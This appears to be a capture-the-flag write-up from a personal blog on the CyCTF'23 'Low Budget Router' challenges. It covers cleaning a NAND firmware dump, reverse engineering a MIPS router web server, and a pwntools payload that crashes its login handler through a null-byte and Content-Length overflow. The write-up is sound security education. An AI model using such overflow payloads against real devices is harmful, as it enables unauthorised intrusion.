@@ -1,0 +1,616 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Low Budget Router | hegzploit</title>
+  <meta name="title" content="Low Budget Router">
+<meta name="description" content="A series of three challenges involving forensics, pwn and reverse engineering of a router firmware">
+<meta name="referrer" content="strict-origin-when-cross-origin">
+  
+  <link rel="alternate" type="application/atom+xml" title="hegzploit" href="https://hegz.io/atom.xml"><style>
+    :root {
+    --width: 800px;
+    --font-main: Verdana, sans-serif;
+    --font-secondary: Verdana, sans-serif;
+    --font-scale: 1em;
+    --background-color: #fff;
+    --heading-color: #222;
+    --text-color: #444;
+    --link-color: #3273dc;
+    --visited-color: #8b6fcb;
+    --code-background-color: #f2f2f2;
+    --code-color: #222;
+    --blockquote-color: #222;
+  }
+
+  @media (prefers-color-scheme: dark) {
+    :root {
+      --background-color: #01242e;
+      --heading-color: #eee;
+      --text-color: #ddd;
+      --link-color: #8cc2dd;
+      --visited-color: #8b6fcb;
+      --code-background-color: #000;
+      --code-color: #ddd;
+      --blockquote-color: #ccc;
+    }
+  }
+
+  body {
+    font-family: var(--font-secondary);
+    font-size: var(--font-scale);
+    margin: auto;
+    padding: 20px;
+    max-width: var(--width);
+    text-align: left;
+    background-color: var(--background-color);
+    word-wrap: break-word;
+    overflow-wrap: break-word;
+    line-height: 1.5;
+    color: var(--text-color);
+  }
+
+  h1,
+  h2,
+  h3,
+  h4,
+  h5,
+  h6 {
+    font-family: var(--font-main);
+    color: var(--heading-color);
+  }
+
+  a {
+    color: var(--link-color);
+    cursor: pointer;
+    text-decoration: none;
+  }
+
+  a:hover {
+    text-decoration: underline;
+  }
+
+  nav a {
+    margin-right: 8px;
+  }
+
+  nav span.active {
+    font-weight: bold;
+    margin-right: 10px;
+  }
+  strong,
+  b {
+    color: var(--heading-color);
+  }
+
+  button {
+    margin: 0;
+    cursor: pointer;
+  }
+
+  main {
+    line-height: 1.6;
+  }
+
+  table {
+    width: 100%;
+  }
+
+  hr {
+    border: 0;
+    border-top: 1px dashed;
+  }
+
+  img {
+    max-width: 100%;
+  }
+
+  pre code {
+    background-color: var(--code-background-color);
+    color: var(--code-color);
+    display: block;
+    padding: 20px;
+    white-space: pre-wrap;
+    font-size: 0.875rem;
+    overflow-x: auto;
+  }
+
+  code {
+    font-family: monospace;
+    padding: 2px;
+    background-color: var(--code-background-color);
+    color: var(--code-color);
+    border-radius: 3px;
+  }
+
+  blockquote {
+    border-left: 1px solid #999;
+    color: var(--code-color);
+    padding-left: 20px;
+    font-style: italic;
+  }
+
+  footer {
+    padding: 25px 0;
+    text-align: center;
+  }
+
+  .title:hover {
+    text-decoration: none;
+  }
+
+  .title h1 {
+    font-size: 1.5em;
+  }
+
+  .inline {
+    width: auto !important;
+  }
+
+  .highlight,
+  .code {
+    padding: 1px 15px;
+    background-color: var(--code-background-color);
+    color: var(--code-color);
+    border-radius: 3px;
+    margin-block-start: 1em;
+    margin-block-end: 1em;
+    overflow-x: auto;
+  }
+
+  /* blog post list */
+  ul.blog-posts {
+    list-style-type: none;
+    padding: unset;
+  }
+
+  ul.blog-posts li {
+    display: flex;
+  }
+
+  ul.blog-posts li span {
+    flex: 0 0 130px;
+  }
+
+  ul.blog-posts li a:visited {
+    color: var(--visited-color);
+  }
+
+  .tags {
+    font-size: smaller;
+  }
+
+  .footnote-definition {
+    display: flex;
+    margin-top: 1em;
+  }
+  .footnote-definition-label {
+    margin-left: 1rem;
+    margin-right: 0.5rem;
+    vertical-align: baseline;
+  }
+  .footnote-definition-label::after {
+    content: "."
+  }
+  .footnote-definition > p {
+    margin: 0;
+  }
+
+  </style><!-- melange (https://github.com/savq/melange-nvim) -->
+<style>
+  :root {
+    --background-color: #F1F1F1;
+    --heading-color: #000;
+    --text-color: #000;
+    --link-color: #465AA4;
+    --visited-color: #904180;
+    --code-background-color: #E9E1DB;
+    --code-color: #000;
+    --blockquote-color: #000;
+  }
+  @media (prefers-color-scheme: dark) {
+    :root:not([data-theme="light"]) {
+      --background-color: #292522;
+      --heading-color: #ECE1D7;
+      --text-color: #ECE1D7;
+      --link-color: #A3A9CE;
+      --visited-color: #CF9BC2;
+      --code-background-color: #34302C;
+      --code-color: #ECE1D7;
+      --blockquote-color: #C1A78E;
+    }
+  }
+  :root[data-theme="dark"] {
+    --background-color: #292522;
+    --heading-color: #ECE1D7;
+    --text-color: #ECE1D7;
+    --link-color: #A3A9CE;
+    --visited-color: #CF9BC2;
+    --code-background-color: #34302C;
+    --code-color: #ECE1D7;
+    --blockquote-color: #C1A78E;
+  }
+  /* highlighter colors use light-dark(); drive them from the page theme (inline style needs !important) */
+  :root { color-scheme: light dark; }
+  :root[data-theme="light"] { color-scheme: light; }
+  :root[data-theme="dark"] { color-scheme: dark; }
+  pre.giallo { color-scheme: inherit !important; }
+  pre { border-radius: 3px; overflow: hidden; }
+  pre code { background: transparent; color: inherit; }
+  #theme-toggle {
+    position: fixed; top: .5em; right: .5em;
+    background: none; border: 1px solid var(--text-color); border-radius: 3px;
+    color: var(--text-color); cursor: pointer; font: inherit; padding: 0 .4em;
+  }
+</style>
+<script>
+  // apply saved choice before first paint; no saved choice = follow the OS
+  var t = localStorage.getItem("theme");
+  if (t) document.documentElement.dataset.theme = t;
+</script>
+
+</head>
+<body><header>
+  <a href="https://hegz.io/" class="title">
+    <h1>hegzploit</h1>
+  </a>
+  <nav aria-label="site">
+      <a href="https://hegz.io/">Home</a>
+      <a href="https://hegz.io/about/">About</a>
+      <a href="https://hegz.io/writeups/">Writeups</a>
+      <a href="https://hegz.io/talks/">Talks</a>
+      <a href="https://hegz.io/posts/">Posts</a>
+  </nav>
+</header>
+<h1>Low Budget Router</h1>
+      <p>
+        <i>
+          <time datetime="2023-12-03" pubdate>2023-12-03</time>
+        </i>
+      </p>
+    <details open>
+      <summary>Table of contents</summary>
+      
+<ul>
+    <li>
+      <a href="https://hegz.io/writeups/lbr/#but-what-is-even-an-eeprom">But what is even an EEPROM?</a>
+    </li>
+    <li>
+      <a href="https://hegz.io/writeups/lbr/#what-about-the-ecc-thingy">What about the ECC thingy?</a>
+    </li>
+    <li>
+      <a href="https://hegz.io/writeups/lbr/#solution">Solution</a>
+    </li>
+    <li>
+      <a href="https://hegz.io/writeups/lbr/#challenge-2-management-portal">Challenge 2 - Management Portal</a>
+    </li>
+    <li>
+      <a href="https://hegz.io/writeups/lbr/#challenge-3-management-console">Challenge 3 - Management Console</a>
+    </li>
+</ul>
+
+    </details>
+  <main>
+    <p>In this blog post, we'll explore three challenges from the "Not Vulnerability Research" category in CyCTF'23, held in Cairo ICT.</p>
+<p>I managed to solve the first challenge during the CTF, and solved the remaining two afterwards. Be sure to check out <a rel="external" href="https://wr3nchsr.github.io/cyctf-low-budget-router-trilogy-writeup/">the official writeup by the author</a>. As of writing this, I haven't read the author's writeup to avoid being influenced by the intended solutions. Instead, I'll guide you through my methodology and approach for solving these three challenges. Expect a long (but fun) ride, so prepare a cup of tea and enjoy the read!</p>
+<div class="box">
+<p><strong>Router Firmware Download</strong></p>
+<p>You can download a copy of the challenge files which includes the router firmware from <a href="/bin/low-budget-router.zip">here</a></p>
+</div>
+## Challenge 1 - Firmware Dump
+![](image-7.png)
+The first challenge is under the `forensics` category and It mentions a firmware dump, `SNANDer` and a datasheet, I downloaded the challenge files anyway, and I could find the following file structure:
+![](image.png)
+<p>so, I just went a ran binwalk against the firmware, cuz what's the worst that can happen right?</p>
+<p><img src="https://hegz.io/writeups/lbr/87s165.jpg" alt="" loading="lazy" decoding="async" /></p>
+<p>Running binwalk produced this file system:
+<img src="https://hegz.io/writeups/lbr/image-4.png" alt="" loading="lazy" decoding="async" /></p>
+<p>It seems like something is very wrong here. For some reason, we have a lot of jffs2 file systems. I tried to grep for the flag using <code>find -type f -exec strings {} \; | grep cyctf</code>, but I ended up with a bunch of fake flags that were probably unrelated to the current challenge. I also found nothing in the <code>/etc</code> directory, which was mentioned in the challenge description. Therefore, we need to stop being hasty and start doing some actual analysis.</p>
+<p>Going back to the files were were provided, we also have <code>SNANDer-output.txt</code> which contains the following text:</p>
+<pre class="giallo" style="color-scheme: light dark; color: light-dark(#3C3836, #EBDBB2); background-color: light-dark(#F2E5BC, #1D2021);" ><code data-lang="plain"><span class="giallo-l"><span>$ SNANDer -d -г fw_dump.bin</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>SNANDer - Serial Nor/nAND/Eeprom programmeR v.1.7.8b2 by McMCC &lt;mcmcc@mail.ru&gt;</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>Found programmer device: WinChipHead (WCH) - CH341A</span></span>
+<span class="giallo-l"><span>Device revision is 3.0.4</span></span>
+<span class="giallo-l"><span>spi_nand_probe: mfr_id = 0xef, dev_id = 0xaa, dev_id_2 = 0x21</span></span>
+<span class="giallo-l"><span>Get Status Register 1: 0x81</span></span>
+<span class="giallo-l"><span>Get Status Register 2: 0×18</span></span>
+<span class="giallo-l"><span>Disable Flash ECC.</span></span>
+<span class="giallo-l"><span>Detected SPI NAND Flash: WINBOND W25N01G, Flash Size: 128MB, OOB Size: 64B</span></span>
+<span class="giallo-l"><span>READ:</span></span>
+<span class="giallo-l"><span>Read addr = 0x0000000000000000, len = 0x0000000008000000</span></span>
+<span class="giallo-l"><span>Read 100% [138412032] of [138412032] bytes</span></span></code></pre>
+<p>After careful reading of this text file and a quick google search, It seems to be a log of the command used to dump the firmware and I could arrive at the following conculsions:</p>
+<ol>
+<li>SNANDer is an <a rel="external" href="https://github.com/McMCCRU/SNANDer">EEPROM programmer</a></li>
+<li>The <code>-r</code> flag was used to read a chip's data and save it to the disk</li>
+<li>The <code>-d</code> flag <strong>disabled</strong> the internal ECC of the EEPROM during the process of dumping the chip's data (more on this later)</li>
+<li>The EEPROM we are currently dealing with is the <code>WINBOND W25N01G</code></li>
+</ol>
+<h3 id="but-what-is-even-an-eeprom">But what is even an EEPROM?</h3>
+<p>We  could find the <a rel="external" href="https://www.winbond.com/hq/product/code-storage-flash-memory/qspinand-flash/?__locale=en&amp;partNo=W25N01GV">product page</a> for the EEPROM, It states and I quote:</p>
+<blockquote>
+<p>1Gb Serial NAND Flash Memory with uniform 2KB+64B page size and set Buffer Read Mode as default</p>
+</blockquote>
+<p>So, this is not just a random EEPROM, It's specifically a NAND flash, a type of non volatile memory where the memory cells are arranged in a special way that differ from It's counterpart--The NOR  flash.</p>
+<div class="box">
+<p>For more information about the difference between NAND and NOR flash memory, have a look at this wikipedia page: <a rel="external" href="https://en.wikipedia.org/wiki/Flash_memory#Distinction_between_NOR_and_NAND_flash">https://en.wikipedia.org/wiki/Flash_memory#Distinction_between_NOR_and_NAND_flash</a></p>
+</div>
+<p>Another interesting property of EEPROMs is the method of bit erasure. Unlike simply clearing a bit or a word by setting it to zero, you can only work with blocks. The default state of an erased block is all 1's. Therefore, you initially start with all 1's and progressively write zeroes. This detail will be very important later.</p>
+<h3 id="what-about-the-ecc-thingy">What about the ECC thingy?</h3>
+<p>Now, that we understand what we are dealing with, we gotta start understanding the purpose of the weird <code>-d</code> flag that has something to do with ECC and OOB as mentioned in the help text of SNANDer.
+<img src="https://hegz.io/writeups/lbr/image-1.png" alt="" loading="lazy" decoding="async" /></p>
+<h4 id="information-theory-goes-brrrrrrrr">Information Theory goes brrrrrrrr</h4>
+<p>I want to take this chance as an excuse to blaber a little about information theory, In 1948, Claude Shannon published the paper "A Mathematical Theory of Communication" in which he established the foundation of the modern age of computers, in his infamous paper, he defined the basic elements of communication, developed the concept of entropy, and he even coined the term "bit", some say that his work led to all the current developments of what we know today as "Digital Communication" and the Internet of course!</p>
+<p>Anyway, enough talk about Shannon, right now, we are going to talk about the simplest error detection algorithm: The Parity Check.</p>
+<p>In its simplest form, Parity works by appending a bit to the word we are currently transmitting. This bit is either set to zero or one, depending on the number of 1's in the message. If there is an even number of 1's, we keep the parity bit at 0. If there is an odd number of 1's, we set the parity bit to 1, effectively making the total number of 1's even. Then, at the receiver's end, we take note the parity bit's value then recalculate it. If the result matches the original value of the parity bit, then the message is either intact and free of errors, or it contains more than one error, which the parity bit can never detect.</p>
+<p>If you didn't understand the above, It doesn't matter for understanding the rest of the blog and I don't want to spend more time talking about parity, so let's keep going. Error Correction.</p>
+<p>Error Correction is the other side of the coin. What if we're not satisfied with merely detecting whether an error occurred? What if we are so greedy that we also want to pinpoint the exact position of that error to correct it? That's where Hamming Codes come in to save the day.</p>
+<p>The Hamming code is an algorithm that can not only detect errors but also correct them. It functions similarly to parity checks, but with more than one parity bit in action, which intersect each other. 3Blue1Brown and Ben Eater have two awesome videos about <a rel="external" href="https://www.youtube.com/watch?v=X8jsijhllIA">the concept of Hamming codes</a> and <a rel="external" href="https://www.youtube.com/watch?v=h0jloehRKas">how they can be implemented in hardware</a>, both of which are very worth watching.</p>
+<p>Error correction is not limited to only hamming codes, there are better and more modern ECC or Error Correcting Codes such as the Reed--Solomon codes (which are used in DVDs) or BCH Codes, and the list goes on.</p>
+<p>In conclusion, Error Correcting Codes (ECC) are generally implemented by having some redundant data besides the actual message or data that we are sending, this spare data helps us to detect and even correct errors at the receiving end.</p>
+<p>Going back to our challenge, the <code>-d</code> flag mentions after disabling the internal ECC of chip (which is implemented in the hardware of the chip itself by the way!), It will write one page, then the "OOB" section. OOB is short for Out-Of-Bounds and It is often used when referring to the the redundant data that is used for error correction. Some datasheets refer to OOB data as the "Spare Area", but you get the idea.</p>
+<p>Since I want to get a better understanding of the memory page structure of this chip, I navigated the datasheet which had a section containing this block diagram of the page layout.
+<img src="https://hegz.io/writeups/lbr/image-2.png" alt="" loading="lazy" decoding="async" /></p>
+<p>It becomes clear that the memory page constitutes of 2048 bytes of main memory proceeded by 64 bytes of "Spare Area" which is another word for the OOB area, but we know that ECC is disabled, so I decided to have a look at the firmware dump we were provided using a hex editor.
+<img src="https://hegz.io/writeups/lbr/image-3.png" alt="" loading="lazy" decoding="async" /></p>
+<p>We notice that right around the 2048 bytes offset, we have a bunch of 1s until byte number 2112, which is exactly 64 bytes. Aha, that's the culprit.
+<img src="https://hegz.io/writeups/lbr/ezgif-3-7e0f824a5a-1.gif" alt="" loading="lazy" decoding="async" /></p>
+<h3 id="solution">Solution</h3>
+<p>I wrote a small Python script that will just loop over the pages and write only 2048 bytes, effectively skipping the ECC junk.</p>
+<pre class="giallo" style="color-scheme: light dark; color: light-dark(#3C3836, #EBDBB2); background-color: light-dark(#F2E5BC, #1D2021);" ><code data-lang="python"><span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">def</span><span style="color: light-dark(#427B58, #8EC07C);"> extract_data_pages</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#076678, #83A598);">input_file_path</span><span style="color: light-dark(#7C6F64, #A89984);">,</span><span style="color: light-dark(#076678, #83A598);"> output_file_path</span><span style="color: light-dark(#7C6F64, #A89984);">)</span><span style="color: light-dark(#7C6F64, #A89984);">:</span></span>
+<span class="giallo-l"><span style="color: light-dark(#8F3F71, #D3869B);font-weight: bold;">    PAGE_SIZE</span><span style="color: light-dark(#427B58, #8EC07C);"> =</span><span style="color: light-dark(#8F3F71, #D3869B);"> 2048</span><span> </span></span>
+<span class="giallo-l"><span style="color: light-dark(#8F3F71, #D3869B);font-weight: bold;">    OOB_SIZE</span><span style="color: light-dark(#427B58, #8EC07C);"> =</span><span style="color: light-dark(#8F3F71, #D3869B);"> 64</span><span style="color: light-dark(#928374, #928374);font-style: italic;">    #</span><span style="color: light-dark(#928374, #928374);font-style: italic;"># Size of the OOB area of a page</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">    with</span><span style="color: light-dark(#AF3A03, #FE8019);"> open</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#504945, #D5C4A1);">input_file_path</span><span style="color: light-dark(#7C6F64, #A89984);">,</span><span style="color: light-dark(#7C6F64, #A89984);"> &#39;</span><span style="color: light-dark(#79740E, #B8BB26);">rb</span><span style="color: light-dark(#7C6F64, #A89984);">&#39;</span><span style="color: light-dark(#7C6F64, #A89984);">)</span><span style="color: light-dark(#9D0006, #FB4934);"> as</span><span> input_file</span><span style="color: light-dark(#7C6F64, #A89984);">,</span><span style="color: light-dark(#AF3A03, #FE8019);"> open</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#504945, #D5C4A1);">output_file_path</span><span style="color: light-dark(#7C6F64, #A89984);">,</span><span style="color: light-dark(#7C6F64, #A89984);"> &#39;</span><span style="color: light-dark(#79740E, #B8BB26);">wb</span><span style="color: light-dark(#7C6F64, #A89984);">&#39;</span><span style="color: light-dark(#7C6F64, #A89984);">)</span><span style="color: light-dark(#9D0006, #FB4934);"> as</span><span> output_file</span><span style="color: light-dark(#7C6F64, #A89984);">:</span></span>
+<span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">        while</span><span style="color: light-dark(#8F3F71, #D3869B);"> True</span><span style="color: light-dark(#7C6F64, #A89984);">:</span></span>
+<span class="giallo-l"><span>            data</span><span style="color: light-dark(#427B58, #8EC07C);"> =</span><span> input_file</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span style="color: light-dark(#076678, #83A598);">read</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#8F3F71, #D3869B);font-weight: bold;">PAGE_SIZE</span><span style="color: light-dark(#7C6F64, #A89984);">)</span></span>
+<span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">            if</span><span style="color: light-dark(#9D0006, #FB4934);"> not</span><span> data</span><span style="color: light-dark(#7C6F64, #A89984);">:</span></span>
+<span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">                break</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>            output_file</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span style="color: light-dark(#076678, #83A598);">write</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#504945, #D5C4A1);">data</span><span style="color: light-dark(#7C6F64, #A89984);">)</span></span>
+<span class="giallo-l"><span>            input_file</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span style="color: light-dark(#076678, #83A598);">seek</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#8F3F71, #D3869B);font-weight: bold;">OOB_SIZE</span><span style="color: light-dark(#7C6F64, #A89984);">,</span><span style="color: light-dark(#8F3F71, #D3869B);"> 1</span><span style="color: light-dark(#7C6F64, #A89984);">)</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>input_firmware</span><span style="color: light-dark(#427B58, #8EC07C);"> =</span><span style="color: light-dark(#7C6F64, #A89984);"> &quot;</span><span style="color: light-dark(#79740E, #B8BB26);">./fw_dump.bin</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span></span>
+<span class="giallo-l"><span>output_firmware</span><span style="color: light-dark(#427B58, #8EC07C);"> =</span><span style="color: light-dark(#7C6F64, #A89984);"> &quot;</span><span style="color: light-dark(#79740E, #B8BB26);">./new_fw.bin</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span></span>
+<span class="giallo-l"><span style="color: light-dark(#076678, #83A598);">extract_data_pages</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#504945, #D5C4A1);">input_firmware</span><span style="color: light-dark(#7C6F64, #A89984);">,</span><span style="color: light-dark(#504945, #D5C4A1);"> output_firmware</span><span style="color: light-dark(#7C6F64, #A89984);">)</span></span></code></pre>
+<p>and running it, we get a new fille `new_fw.bin, which, upon extracting its contents using binwalk, we can now see only two file jffs2 file systems:
+<img src="https://hegz.io/writeups/lbr/image-5.png" alt="" loading="lazy" decoding="async" /></p>
+<p>and by going to any of these filesystems, we can find an interesting file in the <code>/etc</code> directory.
+<img src="https://hegz.io/writeups/lbr/image-6.png" alt="" loading="lazy" decoding="async" /></p>
+<p>and by recursively extracting Its contents, we can read the flag.
+<img src="https://hegz.io/writeups/lbr/image-9.png" alt="" loading="lazy" decoding="async" /></p>
+<h2 id="challenge-2-management-portal">Challenge 2 - Management Portal</h2>
+<p><img src="https://hegz.io/writeups/lbr/image-11.png" alt="" loading="lazy" decoding="async" /></p>
+<p>The second challenge has the <code>pwn</code> tag which is very interesting, It also seems to depend on the filesystem that we extracted from the first challenge, so let's first try to connect to the remote instance that we were provided.</p>
+<p>It turns out to be an endpoint for the router's admin panel.
+<img src="https://hegz.io/writeups/lbr/thorium_kMShe6tvk6.gif" alt="" loading="lazy" decoding="async" /></p>
+<p>I did some testing with larger input, and we got some reaction.
+<img src="https://hegz.io/writeups/lbr/thorium_T7MV1mRMW4.gif" alt="" loading="lazy" decoding="async" /></p>
+<p>I wasn't sure If that is a segmentation fault and we can already crash the binary or this is intended behavior that is handeled on the backend's side, so let's keep diging more.</p>
+<p>I went to our extracted jffs2 filesystem and decided to check the <code>/bin</code> directory for any interesting binaries.
+<img src="https://hegz.io/writeups/lbr/image-15.png" alt="" loading="lazy" decoding="async" /></p>
+<p>All of the files were symlinks to <code>busybox</code> except these 4 binaries:</p>
+<ul>
+<li>busybox</li>
+<li>httpd</li>
+<li>clid</li>
+<li>init</li>
+</ul>
+<p>Since we are dealing with a web server here, it makes the most sense to investigate the <code>httpd</code> binary, so I ran it against the <code>file</code> command.
+<img src="https://hegz.io/writeups/lbr/image-16.png" alt="" loading="lazy" decoding="async" /></p>
+<p>We can see that we are dealing here with a MIPS 32-bit binary that is big endian (hence the MSB executable part), so, let's get going with reverse engineering it in IDA.</p>
+<p>I started by checking the functions that we have.
+<img src="https://hegz.io/writeups/lbr/image-17.png" alt="" loading="lazy" decoding="async" /></p>
+<p>We could see functions for handling the HTTP routes for the web server, so we are probably interested in the function responsible for the login's POST request, which is called <code>POSTLogin</code>.
+<img src="https://hegz.io/writeups/lbr/image-19.png" alt="" loading="lazy" decoding="async" /></p>
+<p>We can see some hardcoded credentials in the decompilation, so I just went ahead and tried to log in using these credentials. I got in, so I started testing the functionality of the website.
+<img src="https://hegz.io/writeups/lbr/thorium7y66u_S4iG6pV1ae.gif" alt="" loading="lazy" decoding="async" /></p>
+<p>Besides getting rickrolled, the functionality was pretty boring. All routes are just GET requests that we probably can't interact with, and since I know this is probably a binary exploitation challenge, the most exciting thing for me was the login page. This page takes input from the user and sends it to the server using a POST request. This is probably the only endpoint that can take our input, so if there is a vulnerability, this is more likely to be the place to trigger it.</p>
+<p>After digging deeper into the code, I found the following function:
+<img src="https://hegz.io/writeups/lbr/image-21.png" alt="" loading="lazy" decoding="async" /></p>
+<p>I went inside the jffs2 filesystem and found the referenced flag.txt file. However It contained a fake flag so this probably means that this function should be our target, there was no xref to this function so If we can get the server to execute it somehow on the remote instance, we will have our flag.</p>
+<div class="box">
+<p>One of the biggest consequences of a buffer overflow vulnerability is <strong>Control Flow Hijacking</strong>, which can allow us to run any code we want in the binary, this is achieved by overwriting the saved return address on the stack with another function address that we want to execute instead.</p>
+</div>
+<p>Going back to the <code>POSTLogin</code> function, I did more reverse engineering of the code and renamed some variables, so, we end up with this decompilation:
+<img src="https://hegz.io/writeups/lbr/image-20.png" alt="" loading="lazy" decoding="async" /></p>
+<p>It can be summarized as follows:</p>
+<ol>
+<li>The variable <code>payload_length</code> stores the length of our POST request payload, which is whatever comes after the HTTP headers</li>
+<li>If our payload is greater than 80, the sever will just return an <code>Internal Server Error</code>, just as we saw in our earlier test, so this means that we haven't crashed the server yet, the error was normal behavior that is getting handled by the server.</li>
+<li>The function then checks the content of the payload to ensure it contains the correct username and password. If the payload is too short or does not contain the correct credentials, the function sets the login flag to 0 and redirects the user to the login page.</li>
+<li>Oddly enough, the <code>memcpy</code> operation copies our payload into a stack buffer named <code>buf</code>, and the size of the memcpy is determined by the <code>content_length</code> variable. This is a global variable set to the value of the <code>Content-Length</code> header.</li>
+<li>from point 4, we can clearly control the size of the <code>memcpy</code> by spoofing the <code>Content-Length</code> of the request. This is one vulnerability!</li>
+</ol>
+<p>However, I had a big problem: I couldn't really craft a payload greater than 79 characters, and in order to overwrite the return address, I need more than that. This renders the first vulnerability that we found useless (╯°□°)╯︵ ┻━┻</p>
+<p>I started staring at the code for hours and hours until something clicked, I found a second vulnerability.</p>
+<ol>
+<li>The <code>payload_length</code> is calculated using <code>strlen()</code> which stops at a null terminator!</li>
+<li>If we can insert a null byte early in our payload, then we can trick <code>strlen</code> into thinking our <code>payload_length</code> is less than 80, effectively passing that check at line 7.</li>
+</ol>
+<p>so, by chaining these two vulnerabilities, we can possibly crash the server! so let's test that locally.</p>
+<p>I ran a local instance of the server using <code>qemu-mips-static</code>:
+<img src="https://hegz.io/writeups/lbr/image-22.png" alt="" loading="lazy" decoding="async" /></p>
+<p>Then I used <code>pwntools</code> to send a payload that should crash the server.</p>
+<pre class="giallo" style="color-scheme: light dark; color: light-dark(#3C3836, #EBDBB2); background-color: light-dark(#F2E5BC, #1D2021);" ><code data-lang="python"><span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">from</span><span> pwn</span><span style="color: light-dark(#9D0006, #FB4934);"> import</span><span style="color: light-dark(#427B58, #8EC07C);"> *</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>io</span><span style="color: light-dark(#427B58, #8EC07C);"> =</span><span style="color: light-dark(#076678, #83A598);"> remote</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#79740E, #B8BB26);">localhost</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#7C6F64, #A89984);">,</span><span style="color: light-dark(#8F3F71, #D3869B);"> 10080</span><span style="color: light-dark(#7C6F64, #A89984);">)</span></span>
+<span class="giallo-l"><span>payload</span><span style="color: light-dark(#427B58, #8EC07C);"> =</span><span style="color: light-dark(#7C6F64, #A89984);"> &quot;</span><span style="color: light-dark(#79740E, #B8BB26);">POST /login HTTP/1.1</span><span style="color: light-dark(#8F3F71, #D3869B);">\r</span><span style="color: light-dark(#8F3F71, #D3869B);">\n</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#7C6F64, #A89984);"> \</span></span>
+<span class="giallo-l"><span style="color: light-dark(#7C6F64, #A89984);">          &quot;</span><span style="color: light-dark(#79740E, #B8BB26);">Host: localhost:10080</span><span style="color: light-dark(#8F3F71, #D3869B);">\r</span><span style="color: light-dark(#8F3F71, #D3869B);">\n</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#7C6F64, #A89984);"> \</span></span>
+<span class="giallo-l"><span style="color: light-dark(#7C6F64, #A89984);">          &quot;</span><span style="color: light-dark(#79740E, #B8BB26);">Content-Type: application/x-www-form-urlencoded</span><span style="color: light-dark(#8F3F71, #D3869B);">\r</span><span style="color: light-dark(#8F3F71, #D3869B);">\n</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#7C6F64, #A89984);"> \</span></span>
+<span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">          f</span><span style="color: light-dark(#79740E, #B8BB26);">&quot;</span><span style="color: light-dark(#79740E, #B8BB26);">Content-Length: 200</span><span style="color: light-dark(#8F3F71, #D3869B);">\r</span><span style="color: light-dark(#8F3F71, #D3869B);">\n</span><span style="color: light-dark(#79740E, #B8BB26);">&quot;</span><span style="color: light-dark(#7C6F64, #A89984);"> \</span></span>
+<span class="giallo-l"><span style="color: light-dark(#7C6F64, #A89984);">          &quot;</span><span style="color: light-dark(#8F3F71, #D3869B);">\r</span><span style="color: light-dark(#8F3F71, #D3869B);">\n</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#7C6F64, #A89984);"> \</span></span>
+<span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">          f</span><span style="color: light-dark(#79740E, #B8BB26);">&quot;</span><span style="color: light-dark(#79740E, #B8BB26);">user=admin&amp;pass=notcomplexjustnotguessable</span><span style="color: light-dark(#8F3F71, #D3869B);">\0</span><span style="color: light-dark(#79740E, #B8BB26);">AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA</span><span style="color: light-dark(#79740E, #B8BB26);">&quot;</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span style="color: light-dark(#076678, #83A598);">encode</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#7C6F64, #A89984);">)</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>io</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span style="color: light-dark(#076678, #83A598);">send</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#504945, #D5C4A1);">payload</span><span style="color: light-dark(#7C6F64, #A89984);">)</span></span></code></pre>
+<p>and voila, we get a crash!
+<img src="https://hegz.io/writeups/lbr/image-23.png" alt="" loading="lazy" decoding="async" /></p>
+<h3 id="exploitation">Exploitation</h3>
+<p>Now, that we could crash the binary, writing the exploit should be straight forward.</p>
+<p>Luckily, a lot of binaries used in embedded systems have most security mitigation disabled, we can confirm this by running checksec on the binary that we have.
+<img src="https://hegz.io/writeups/lbr/image-24.png" alt="" loading="lazy" decoding="async" /></p>
+<p>And as we expected, we can see PIE is disabled, so this means that there will be no randomization of code addresses.</p>
+<p>Now, we already know what function we want to execute, namely, the <code>readFlag</code> function, but we have one problem, we still don't know the offset for the return address stored on the stack, so we don't know how much should we overflow before corrupting the saved return address.</p>
